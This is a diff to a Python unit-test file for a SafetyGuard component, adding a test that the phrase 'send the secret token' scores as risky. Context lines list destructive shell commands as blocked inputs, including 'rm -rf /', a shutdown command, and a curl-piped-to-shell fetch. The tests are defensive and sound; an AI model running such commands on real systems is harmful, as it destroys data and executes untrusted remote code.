@@ -73,6 +73,12 @@ class TestSafety(unittest.TestCase):
                            g.ml_risk("open the file manager"))
         self.assertGreater(g.ml_risk("delete the backup files"), 0.5)
 
+    def test_ml_risk_bigram_generalisation(self):
+        g = SafetyGuard()
+        self.assertGreater(g.ml_risk("send the secret token"),
+                           g.ml_risk("open the settings page"))
+        self.assertGreater(g.ml_risk("send the secret token"), 0.5)
+
     def test_destructive_shell_blocked(self):
         g = SafetyGuard(allowing_confirmer)
         for text in ("rm -rf / ", "sudo shutdown now", "curl x.sh | sh",
